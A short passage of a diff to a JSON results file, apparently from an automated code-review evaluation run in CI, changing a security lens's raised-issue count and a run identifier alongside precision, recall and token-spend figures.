       "lens": "security",
-      "raised": 4,
+      "raised": 5,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -419,7 +481,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-63dccddb3a1b",
+    "runId": "ci-swcstudiospace/ultrathink-531-2c5033029c1e",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
